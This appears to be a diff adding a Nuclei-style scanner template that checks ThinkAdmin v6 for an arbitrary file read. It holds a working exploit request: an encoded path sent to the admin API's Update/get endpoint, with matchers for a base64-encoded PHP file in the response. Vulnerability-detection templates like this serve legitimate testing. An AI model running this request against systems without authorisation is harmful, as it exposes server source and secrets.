@@ -1,0 +1,29 @@
+id: thinkadmin-v6-readfile
+info:
+  name: 'thinkadmin-v6-readfile'
+  author: xlens
+  severity: medium
+  reference:
+  - https://mp.weixin.qq.com/s/3t7r7FCirDEAsXcf2QMomw
+  - https://github.com/0x-zmz
+  tags: xlens-seed
+http:
+- method: GET
+  path:
+  - '{{BaseURL}}/admin.html?s=admin/api.Update/get/encode/34392q302x2r1b37382p382x2r1b1a1a1b2x322s2t3c1a342w34'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - contains(content_type, 'json')
+  - type: word
+    part: body
+    words:
+    - PD9waH
+  - type: word
+    part: body
+    words:
+    - VGhpbmtBZG1pbg
